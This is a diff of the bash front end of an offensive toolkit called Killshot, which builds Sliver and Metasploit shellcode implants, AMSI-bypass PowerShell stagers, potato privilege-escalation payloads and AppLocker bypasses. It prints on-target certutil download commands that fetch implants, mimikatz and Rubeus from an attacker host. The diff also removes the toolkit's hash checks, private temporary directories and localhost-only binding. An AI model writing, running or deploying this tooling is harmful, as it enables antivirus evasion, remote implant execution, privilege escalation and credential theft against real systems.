@@ -3,8 +3,6 @@
 # Killshot - Polymorphic AV/AMSI Bypass Toolkit
 # =============================================================
 
-umask 077
-
 SCRIPT_DIR="$(cd "$(dirname "$0")" && pwd)"
 
 # ─── Banner ──────────────────────────────────────────────────
@@ -30,18 +28,12 @@ show_help() {
     echo "  Converts any PE/.NET tool to in-memory shellcode via Donut + runner.exe"
     echo ""
     echo "  COMMANDS"
-    echo "    killshot <protocol> <target>      Killshot authentication and modules"
-    echo "    killshot -M help                  List Killshot modules"
-    echo "    killshot -M <module> help         Show module-specific help"
-    echo "    killshot validate [options]       Validate all modules (WinPEAS last)"
     echo "    killshot generate [flags] [opts]  Generate specific components (or --all)"
-    echo "    killshot service --service NAME  Generate a service-aware EXE locally"
     echo "    killshot tool <name> [opts]       Convert a single tool to shellcode"
     echo "    killshot stager <name> [opts]     Generate PS1 stager for a tool"
     echo "    killshot list                     List available tools and status"
     echo "    killshot check                    Verify toolkit installation"
     echo "    killshot serve [port]             Start HTTP server for workspace"
-    echo "    killshot dashboard [options]      Analyze PrivescCheck/Invoke-ADEnum reports"
     echo "    killshot amsi                     Print AMSI bypass one-liner for WinRM/PS"
     echo "    killshot ps1 <file> [port]        XOR-encrypt a PS1 and generate loader stub"
     echo "    killshot winpeas [opts]           Obfuscate winPEAS + convert to shellcode"
@@ -54,7 +46,7 @@ show_help() {
     echo "    --runner               Polymorphic runner.exe"
     echo "    --stager               PowerShell stager with AMSI bypass"
     echo "    --inline               Inline stager: no runner PE on disk (beats Bearfoos.A!ml)"
-    echo "    --potato <name>        Single potato (GodPotato, SigmaPotato, PrintNotifyPotato, PrintSpoofer, BadPotato, EfsPotato, SweetPotato)"
+    echo "    --potato <name>        Single potato (GodPotato, PrintSpoofer, BadPotato, EfsPotato, SweetPotato)"
     echo "    --potatoes             All potato exploits"
     echo "    --tool <name>          Single tool to shellcode (see killshot list)"
     echo "    --tools                All offensive tools to shellcode"
@@ -91,8 +83,6 @@ show_help() {
     echo "    killshot generate -l 10.10.14.5 --stager         # Just stager.ps1"
     echo "    killshot generate -l 10.10.14.5 --runner --stager  # Runner + stager"
     echo "    killshot generate --potato GodPotato             # Single potato"
-    echo "    killshot generate --potato SigmaPotato           # Windows 11 candidate"
-    echo "    killshot generate --potato PrintNotifyPotato     # PrintNotify COM candidate"
     echo "    killshot generate --potato SweetPotato           # SweetPotato (newer)"
     echo "    killshot generate --potatoes -l 10.10.14.5       # All potatoes"
     echo "    killshot generate --tool Certify                 # Single tool"
@@ -111,15 +101,14 @@ show_help() {
     echo "    killshot list                                    # Show tools"
     echo "    killshot clean                                   # Wipe workspace"
     echo "    killshot serve                                   # HTTP server"
-    echo "    killshot dashboard --open                       # Local tabbed assessment UI"
     echo ""
     echo "  ON TARGET"
     echo "    certutil -urlcache -split -f http://LHOST:PORT/runner.exe %TEMP%\\r.exe"
-    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/implant.enc -sha256 <ENC_SHA256>"
-    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/rubeus.enc -sha256 <ENC_SHA256>"
-    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/mimikatz.enc -sha256 <ENC_SHA256>"
-    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/seatbelt.enc -sha256 <ENC_SHA256>"
-    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/godpotato.enc -sha256 <ENC_SHA256>"
+    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/implant.enc"
+    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/rubeus.enc"
+    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/mimikatz.enc"
+    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/seatbelt.enc"
+    echo "    %TEMP%\\r.exe -remote http://LHOST:PORT/godpotato.enc"
     echo "    (any .enc file works — see 'killshot list')"
     echo ""
     echo "  AMSI BYPASS (run in WinRM/PS session before IEX)"
@@ -135,7 +124,6 @@ if [ -L "$0" ]; then
     REAL_PATH="$(readlink -f "$0")"
     SCRIPT_DIR="$(cd "$(dirname "$REAL_PATH")" && pwd)"
 fi
-export PYTHONPATH="$SCRIPT_DIR/vendor${PYTHONPATH:+:$PYTHONPATH}"
 
 # ─── Detect platform ─────────────────────────────────────────
 
@@ -174,26 +162,6 @@ mkdir -p "$WORKSPACE" 2>/dev/null
 
 MODE=""
 case "${1:-}" in
-    ssh|winrm|smb|mssql)
-        exec python3 "$SCRIPT_DIR/killshot_cli.py" "$@";;
-    -M|--module)
-        exec python3 "$SCRIPT_DIR/killshot_cli.py" "$@";;
-    validate)
-        shift
-        exec python3 "$SCRIPT_DIR/killshot_validate.py" "$@";;
-    service|service-exe)
-        shift
-        exec python3 "$SCRIPT_DIR/gen_service_exe.py" "$@";;
-    doctor|audit|self-test)
-        exec python3 "$SCRIPT_DIR/killshot_doctor.py";;
-    ops)
-        shift
-        exec python3 "$SCRIPT_DIR/killshot_ops.py" "$@";;
-    tui)
-        exec python3 "$SCRIPT_DIR/killshot_ops.py" tui;;
-    dashboard|report)
-        shift
-        exec python3 "$SCRIPT_DIR/killshot_dashboard.py" "$@";;
     generate|gen)
         MODE="generate"; shift;;
     tool)
@@ -293,23 +261,11 @@ if [ "$MODE" = "stager" ]; then
     fi
     ENC_NAME="${TOOL_NAME:-implant}"
     OUT="${STAGER_OUT:-$WORKSPACE/stager_${ENC_NAME}.ps1}"
-    RUNNER_PATH="$WORKSPACE/$RUNNER_FILE"
-    IMPLANT_PATH="$WORKSPACE/${ENC_NAME}.enc"
-    if [ ! -f "$RUNNER_PATH" ] || [ ! -f "$IMPLANT_PATH" ]; then
-        echo "[!] Stager requires $RUNNER_PATH and $IMPLANT_PATH"
-        exit 1
-    fi
-    RUNNER_SHA256="$(sha256sum "$RUNNER_PATH" | awk '{print $1}')"
-    IMPLANT_SHA256="$(sha256sum "$IMPLANT_PATH" | awk '{print $1}')"
-    STAGER_FORMAT=()
-    [ "$RUNNER_FILE" = "runner.exe" ] && STAGER_FORMAT+=(--runner-raw)
     cd "$SCRIPT_DIR"
     python3 gen_stager.py \
         --runner-url "http://$STAGER_LHOST:$STAGER_PORT/$RUNNER_FILE" \
         --implant-url "http://$STAGER_LHOST:$STAGER_PORT/${ENC_NAME}.enc" \
-        --runner-sha256 "$RUNNER_SHA256" \
-        --implant-sha256 "$IMPLANT_SHA256" \
-        --bypass 6 $STAGER_INLINE "${STAGER_FORMAT[@]}" \
+        --bypass 6 $STAGER_INLINE \
         -o "$OUT"
     echo "[+] Stager : $OUT"
     echo "[+] Serve  : killshot serve $STAGER_PORT  (from $WORKSPACE)"
@@ -320,21 +276,11 @@ fi
 
 if [ "$MODE" = "serve" ]; then
     PORT="${1:-8000}"
-    BIND_ADDR="${2:-127.0.0.1}"
-    SERVE_DIR="$WORKSPACE"
-    if ! [[ "$PORT" =~ ^[0-9]+$ ]] || [ "$PORT" -lt 1 ] || [ "$PORT" -gt 65535 ]; then
-        echo "[!] Invalid port: $PORT"
-        exit 1
-    fi
-    if [ ! -d "$SERVE_DIR" ]; then
-        echo "[!] Workspace does not exist: $SERVE_DIR"
-        exit 1
-    fi
-    echo "[*] Serving $SERVE_DIR on $BIND_ADDR:$PORT"
-    [ "$BIND_ADDR" != "127.0.0.1" ] && [ "$BIND_ADDR" != "::1" ] && \
-        echo "[!] Network-visible server: payload files have no HTTP authentication"
+    SERVE_DIR="${WORKSPACE:-$(pwd)/killshot}"
+    [ ! -d "$SERVE_DIR" ] && SERVE_DIR="$(pwd)"
+    echo "[*] Serving $SERVE_DIR on port $PORT"
     echo "[*] Ctrl+C to stop"
-    exec python3 -m http.server "$PORT" --bind "$BIND_ADDR" --directory "$SERVE_DIR"
+    cd "$SERVE_DIR" && exec python3 -m http.server "$PORT"
 fi
 
 # ─── Mode: amsi ──────────────────────────────────────────────
@@ -591,8 +537,7 @@ if [ "$MODE" = "clean" ]; then
     echo "[*] Cleaning workspace: $WORKSPACE"
     rm -f "$WORKSPACE"/*.enc "$WORKSPACE"/*.exe "$WORKSPACE"/*.ps1 \
           "$WORKSPACE"/*.msi "$WORKSPACE"/*.xml "$WORKSPACE"/*.cs  \
-          "$WORKSPACE"/*.dll "$WORKSPACE"/*.bin "$WORKSPACE"/*.xps1 \
-          "$WORKSPACE"/*.dat
+          "$WORKSPACE"/*.dll "$WORKSPACE"/*.bin "$WORKSPACE"/*.xps1
     echo "[+] Done"
     exit 0
 fi
@@ -790,7 +735,7 @@ DONUTPYEOF
     echo -e "${BLUE}[*]${NC} Serve:  ${CYAN}cd $WORKSPACE && python3 -m http.server 8000${NC}"
     echo -e "${BLUE}[*]${NC} On target:"
     echo -e "    ${YELLOW}certutil -urlcache -split -f http://LHOST:8000/runner.exe %TEMP%\\r.exe${NC}"
-    echo -e "    ${YELLOW}%TEMP%\\r.exe -remote http://LHOST:8000/winpeas.enc -sha256 <ENC_SHA256>${NC}"
+    echo -e "    ${YELLOW}%TEMP%\\r.exe -remote http://LHOST:8000/winpeas.enc${NC}"
     echo ""
     exit 0
 fi
@@ -884,34 +829,6 @@ echo "[*] Platform: $PLATFORM | Framework: $FRAMEWORK | LHOST=$LHOST LPORT=$LPOR
 echo "[*] Workspace: $WORKSPACE"
 echo "[*] Go: $(go version 2>/dev/null || echo 'NOT FOUND — run install.sh')"
 
-# Keep transient payload material private and isolated from other local users.
-umask 077
-RUN_TMP_DIR="$(mktemp -d "${TMPDIR:-/tmp}/killshot.XXXXXXXX")" || {
-    echo "[!] Could not create private temporary directory"
-    exit 1
-}
-trap 'rm -rf -- "$RUN_TMP_DIR"' EXIT INT TERM
-IMPLANT_TMP="$RUN_TMP_DIR/implant.bin"
-SLIVER_RC="$RUN_TMP_DIR/sliver_gen.rc"
-
-encode_runner_payload() {
-    python3 - "$1" "$2" <<'PYEOF'
-import base64
-import secrets
-import sys
-
-source, destination = sys.argv[1:]
-with open(source, "rb") as stream:
-    payload = stream.read()
-if not payload:
-    raise SystemExit("payload is empty")
-key = secrets.randbelow(254) + 1
-encoded = bytes([key]) + bytes(value ^ key for value in payload)
-with open(destination, "wb") as stream:
-    stream.write(base64.b64encode(encoded))
-PYEOF
-}
-
 # Find Donut (needed by potatoes, tools, and loaders)
 DONUT_PY=""
 for p in "/opt/tools/Empire/venv/bin/python3" \
@@ -933,16 +850,16 @@ if [ "$GEN_IMPLANT" = "1" ]; then
         SLIVER_SERVER=$(which sliver-server 2>/dev/null || echo "/opt/tools/bin/sliver-server")
 
         if [ -x "$SLIVER_CLIENT" ] || [ -x "$SLIVER_SERVER" ]; then
-            rm -f -- "$IMPLANT_TMP"
+            rm -f /tmp/implant.bin
 
             if [ "$IMPLANT_TYPE" = "session" ]; then
-                GEN_CMD="generate --${SLIVER_PROTO} ${LHOST}:${LPORT} --os windows --arch amd64 --format shellcode --save $IMPLANT_TMP --skip-symbols --shellcode-encoder none --shellcode-exitopt 3 --shellcode-bypass 1"
+                GEN_CMD="generate --${SLIVER_PROTO} ${LHOST}:${LPORT} --os windows --arch amd64 --format shellcode --save /tmp/implant.bin --skip-symbols --shellcode-encoder none"
             else
-                GEN_CMD="generate beacon --${SLIVER_PROTO} ${LHOST}:${LPORT} --os windows --arch amd64 --format shellcode --save $IMPLANT_TMP --skip-symbols --shellcode-encoder none --shellcode-exitopt 3 --shellcode-bypass 1"
+                GEN_CMD="generate beacon --${SLIVER_PROTO} ${LHOST}:${LPORT} --os windows --arch amd64 --format shellcode --save /tmp/implant.bin --skip-symbols --shellcode-encoder none"
             fi
 
-            echo "$GEN_CMD" > "$SLIVER_RC"
-            echo "exit" >> "$SLIVER_RC"
+            echo "$GEN_CMD" > /tmp/sliver_gen.rc
+            echo "exit" >> /tmp/sliver_gen.rc
             echo "[*] This may take a minute (Sliver is compiling)..."
 
             # Set SLIVER_ROOT_DIR for non-default configs (exegol)
@@ -953,15 +870,15 @@ if [ "$GEN_IMPLANT" = "1" ]; then
 
             # Try sliver-client first (connects to running daemon), fall back to sliver-server
             if [ -x "$SLIVER_CLIENT" ]; then
-                TERM=dumb script -qec "timeout 180 env $SLIVER_ENV $SLIVER_CLIENT --rc $SLIVER_RC" /dev/null 2>&1 | grep -E "Generating|Build|Compil|symbol" | grep -v "/tmp/" || true
+                TERM=dumb script -qec "timeout 180 env $SLIVER_ENV $SLIVER_CLIENT --rc /tmp/sliver_gen.rc" /dev/null 2>&1 | grep -E "Generating|Build|Compil|symbol" | grep -v "/tmp/" || true
             elif [ -x "$SLIVER_SERVER" ]; then
-                TERM=dumb script -qec "timeout 180 env $SLIVER_ENV $SLIVER_SERVER --rc $SLIVER_RC" /dev/null 2>&1 | grep -E "Generating|Build|Compil|symbol" | grep -v "/tmp/" || true
+                TERM=dumb script -qec "timeout 180 env $SLIVER_ENV $SLIVER_SERVER --rc /tmp/sliver_gen.rc" /dev/null 2>&1 | grep -E "Generating|Build|Compil|symbol" | grep -v "/tmp/" || true
             fi
 
-            if [ -f "$IMPLANT_TMP" ]; then
-                encode_runner_payload "$IMPLANT_TMP" "$WORKSPACE/implant.enc"
+            if [ -f /tmp/implant.bin ]; then
+                base64 -w0 /tmp/implant.bin > "$WORKSPACE/implant.enc"
                 echo "[+] Sliver $IMPLANT_TYPE shellcode generated"
-                rm -f -- "$IMPLANT_TMP"
+                rm -f /tmp/implant.bin
                 GENERATED+=("implant.enc")
             else
                 echo "[!] Sliver generation failed"
@@ -986,12 +903,12 @@ if [ "$GEN_IMPLANT" = "1" ]; then
                 -f raw \
                 --encrypt xor \
                 --encrypt-key "$(head -c 16 /dev/urandom | xxd -p)" \
-                -o "$IMPLANT_TMP" 2>&1 | grep -E "Payload|Final|Saved" || true
+                -o /tmp/implant.bin 2>&1 | grep -E "Payload|Final|Saved" || true
 
-            if [ -f "$IMPLANT_TMP" ]; then
-                encode_runner_payload "$IMPLANT_TMP" "$WORKSPACE/implant.enc"
+            if [ -f /tmp/implant.bin ]; then
+                base64 -w0 /tmp/implant.bin > "$WORKSPACE/implant.enc"
                 echo "[+] Metasploit shellcode generated (encrypted)"
-                rm -f -- "$IMPLANT_TMP"
+                rm -f /tmp/implant.bin
                 GENERATED+=("implant.enc")
             else
                 echo "[*] Retrying without encryption..."
@@ -1000,12 +917,12 @@ if [ "$GEN_IMPLANT" = "1" ]; then
                     LHOST="$LHOST" LPORT="$LPORT" \
                     EXITFUNC=thread \
                     -f raw \
-                    -o "$IMPLANT_TMP" 2>&1 | grep -E "Payload|Final|Saved" || true
+                    -o /tmp/implant.bin 2>&1 | grep -E "Payload|Final|Saved" || true
 
-                if [ -f "$IMPLANT_TMP" ]; then
-                    encode_runner_payload "$IMPLANT_TMP" "$WORKSPACE/implant.enc"
+                if [ -f /tmp/implant.bin ]; then
+                    base64 -w0 /tmp/implant.bin > "$WORKSPACE/implant.enc"
                     echo "[+] Metasploit shellcode generated (raw)"
-                    rm -f -- "$IMPLANT_TMP"
+                    rm -f /tmp/implant.bin
                     GENERATED+=("implant.enc")
                 else
                     echo "[!] msfvenom failed"
@@ -1048,25 +965,13 @@ if [ "$GEN_STAGER" = "1" ]; then
     # Use C runner (runner_c.dat) if built, otherwise fall back to Go runner (runner.exe)
     RUNNER_FILE="runner_c.dat"
     [ ! -f "$WORKSPACE/runner_c.dat" ] && RUNNER_FILE="runner.exe"
-    RUNNER_PATH="$WORKSPACE/$RUNNER_FILE"
-    IMPLANT_PATH="$WORKSPACE/implant.enc"
-    if [ ! -f "$RUNNER_PATH" ] || [ ! -f "$IMPLANT_PATH" ]; then
-        echo "[!] Stager requires $RUNNER_PATH and $IMPLANT_PATH"
-        exit 1
-    fi
-    RUNNER_SHA256="$(sha256sum "$RUNNER_PATH" | awk '{print $1}')"
-    IMPLANT_SHA256="$(sha256sum "$IMPLANT_PATH" | awk '{print $1}')"
     INLINE_FLAG=""
     [ "${STAGER_INLINE:-0}" = "1" ] && INLINE_FLAG="--inline"
-    RUNNER_FORMAT_FLAG=""
-    [ "$RUNNER_FILE" = "runner.exe" ] && RUNNER_FORMAT_FLAG="--runner-raw"
     python3 gen_stager.py \
         --runner-url "http://$LHOST:$HTTP_PORT/$RUNNER_FILE" \
         --implant-url "http://$LHOST:$HTTP_PORT/implant.enc" \
-        --runner-sha256 "$RUNNER_SHA256" \
-        --implant-sha256 "$IMPLANT_SHA256" \
         --bypass 6 \
-        -o "$STAGER_OUT" $INLINE_FLAG $RUNNER_FORMAT_FLAG
+        -o "$STAGER_OUT" $INLINE_FLAG
     GENERATED+=("$(basename "$STAGER_OUT")")
 fi
 
@@ -1077,14 +982,7 @@ if [ "$GEN_POTATOES" = "1" ]; then
     if [ -z "$DONUT_PY" ]; then
         echo "[!] Donut not found — cannot generate potato shellcode"
     else
-        if [ -z "${IMPLANT_SHA256:-}" ] && [ -f "$WORKSPACE/implant.enc" ]; then
-            IMPLANT_SHA256="$(sha256sum "$WORKSPACE/implant.enc" | awk '{print $1}')"
-        fi
-        if [ -z "${IMPLANT_SHA256:-}" ] && [ -z "$POTATO_CMD_OVERRIDE" ]; then
-            echo "[!] Default potato command requires $WORKSPACE/implant.enc or a custom --cmd"
-            exit 1
-        fi
-        POTATO_CMD="${POTATO_CMD_OVERRIDE:-cmd /c certutil -urlcache -split -f http://$LHOST:$HTTP_PORT/runner.exe %TEMP%\\r.exe && %TEMP%\\r.exe -remote http://$LHOST:$HTTP_PORT/implant.enc -sha256 $IMPLANT_SHA256}"
+        POTATO_CMD="${POTATO_CMD_OVERRIDE:-cmd /c certutil -urlcache -split -f http://$LHOST:$HTTP_PORT/runner.exe %TEMP%\\r.exe && %TEMP%\\r.exe -remote http://$LHOST:$HTTP_PORT/implant.enc}"
 
         if [ -n "$SINGLE_POTATO" ]; then
             echo "[*] Generating $SINGLE_POTATO shellcode..."
@@ -1146,7 +1044,7 @@ if [ "$GEN_TOOLS" = "1" ]; then
         declare -A TOOL_PARAMS=(
             ["Rubeus"]="triage"
             ["SharpHound"]="-c All --memcache"
-            ["Certify"]="enum-templates"
+            ["Certify"]="find /vulnerable"
             ["Seatbelt"]="-group=all -full"
             ["SharpDPAPI"]="triage"
             ["SharpUp"]="audit"
@@ -1244,12 +1142,12 @@ if [ "$GEN_MSI" = "1" ]; then
 
     # Need implant shellcode — generate if not already present
     IMPLANT_BIN=""
-    if [ -f "$IMPLANT_TMP" ]; then
-        IMPLANT_BIN="$IMPLANT_TMP"
+    if [ -f "/tmp/implant.bin" ]; then
+        IMPLANT_BIN="/tmp/implant.bin"
     elif [ -f "$WORKSPACE/implant.enc" ]; then
         # Decode the base64 .enc back to raw shellcode
-        base64 -d "$WORKSPACE/implant.enc" > "$RUN_TMP_DIR/implant_msi.bin"
-        IMPLANT_BIN="$RUN_TMP_DIR/implant_msi.bin"
+        base64 -d "$WORKSPACE/implant.enc" > /tmp/implant_msi.bin
+        IMPLANT_BIN="/tmp/implant_msi.bin"
     fi
 
     if [ -n "$IMPLANT_BIN" ]; then
@@ -1278,9 +1176,9 @@ if [ "$GEN_MSI" = "1" ]; then
             # wixl unavailable — DLL fallback for rundll32/trusted path bypass
             GENERATED+=("update.dll")
         fi
-        rm -f -- "$RUN_TMP_DIR/implant_msi.bin"
+        rm -f /tmp/implant_msi.bin
     else
-        echo "[!] MSI requires implant shellcode — run with --implant or provide $WORKSPACE/implant.enc"
+        echo "[!] MSI requires implant shellcode — run with --implant or provide /tmp/implant.bin"
     fi
 fi
 
@@ -1291,11 +1189,11 @@ if [ "$GEN_MSBUILD" = "1" ]; then
     echo "[*] Generating MSBuild AppLocker bypass..."
 
     IMPLANT_BIN=""
-    if [ -f "$IMPLANT_TMP" ]; then
-        IMPLANT_BIN="$IMPLANT_TMP"
+    if [ -f "/tmp/implant.bin" ]; then
+        IMPLANT_BIN="/tmp/implant.bin"
     elif [ -f "$WORKSPACE/implant.enc" ]; then
-        base64 -d "$WORKSPACE/implant.enc" > "$RUN_TMP_DIR/implant_msb.bin"
-        IMPLANT_BIN="$RUN_TMP_DIR/implant_msb.bin"
+        base64 -d "$WORKSPACE/implant.enc" > /tmp/implant_msb.bin
+        IMPLANT_BIN="/tmp/implant_msb.bin"
     fi
 
     if [ -n "$IMPLANT_BIN" ]; then
@@ -1306,9 +1204,9 @@ if [ "$GEN_MSBUILD" = "1" ]; then
         if [ -f "$WORKSPACE/build.xml" ]; then
             GENERATED+=("build.xml")
         fi
-        rm -f -- "$RUN_TMP_DIR/implant_msb.bin"
+        rm -f /tmp/implant_msb.bin
     else
-        echo "[!] MSBuild requires implant shellcode — run with --implant or provide $WORKSPACE/implant.enc"
+        echo "[!] MSBuild requires implant shellcode — run with --implant or provide /tmp/implant.bin"
     fi
 fi
 
@@ -1319,11 +1217,11 @@ if [ "$GEN_INSTALLUTIL" = "1" ]; then
     echo "[*] Generating InstallUtil AppLocker bypass..."
 
     IMPLANT_BIN=""
-    if [ -f "$IMPLANT_TMP" ]; then
-        IMPLANT_BIN="$IMPLANT_TMP"
+    if [ -f "/tmp/implant.bin" ]; then
+        IMPLANT_BIN="/tmp/implant.bin"
     elif [ -f "$WORKSPACE/implant.enc" ]; then
-        base64 -d "$WORKSPACE/implant.enc" > "$RUN_TMP_DIR/implant_iu.bin"
-        IMPLANT_BIN="$RUN_TMP_DIR/implant_iu.bin"
+        base64 -d "$WORKSPACE/implant.enc" > /tmp/implant_iu.bin
+        IMPLANT_BIN="/tmp/implant_iu.bin"
     fi
 
     if [ -n "$IMPLANT_BIN" ]; then
@@ -1334,9 +1232,9 @@ if [ "$GEN_INSTALLUTIL" = "1" ]; then
         if [ -f "$WORKSPACE/service.cs" ]; then
             GENERATED+=("service.cs")
         fi
-        rm -f -- "$RUN_TMP_DIR/implant_iu.bin"
+        rm -f /tmp/implant_iu.bin
     else
-        echo "[!] InstallUtil requires implant shellcode — run with --implant or provide $WORKSPACE/implant.enc"
+        echo "[!] InstallUtil requires implant shellcode — run with --implant or provide /tmp/implant.bin"
     fi
 fi
 
@@ -1410,7 +1308,7 @@ fi
 if [ "$HAS_RUNNER" = "1" ]; then
     echo "[*] Runner (polymorphic loader):"
     echo "    certutil -urlcache -split -f http://$LHOST:$HTTP_PORT/runner.exe %TEMP%\\r.exe"
-    echo "    %TEMP%\\r.exe -remote http://$LHOST:$HTTP_PORT/implant.enc -sha256 ${IMPLANT_SHA256:-<ENC_SHA256>}"
+    echo "    %TEMP%\\r.exe -remote http://$LHOST:$HTTP_PORT/implant.enc"
     # Show .enc files available
     ENC_FILES=()
     for f in "${GENERATED[@]}"; do
